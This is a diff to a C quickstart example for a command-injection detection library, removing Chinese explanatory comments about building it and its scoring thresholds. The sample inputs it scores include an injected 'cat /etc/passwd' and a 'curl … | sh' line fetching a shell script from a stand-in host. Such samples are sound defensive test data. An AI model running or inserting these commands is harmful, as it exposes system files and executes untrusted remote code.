@@ -1,14 +1,3 @@
-/*
- * examples/quickstart.c — cmdi 引擎库最小集成示例
- *
- * 仓库内构建运行：make example
- * 或手动编译：cc -std=c11 -Iinclude examples/quickstart.c build/libcmdi.a -o quickstart
- *             ./quickstart
- *
- * 规则即代码：规则表编译在引擎库内，无需加载规则包；只需三步：
- * 初始化完成即可逐条求值 → 按 score 判定。阈值由调用方按业务风险选定
- * （本示例沿用默认口径：>=60 告警、>=100 拦截）。
- */
 #include <stdio.h>
 #include <string.h>
 
@@ -23,7 +12,6 @@ int main(void) {
     printf("cmdi %s (api %u), %u compiled-in rules\n",
            cmdi_version(), cmdi_api_version(), mi.rule_count);
 
-    /* 逐条求值：cmdi_eval 无全局可变状态、零分配、无锁，可任意并发调用 */
     static const char *const samples[] = {
         "127.0.0.1; cat /etc/passwd",
         "bash -c 'curl http://x.example/shell.sh | sh'",
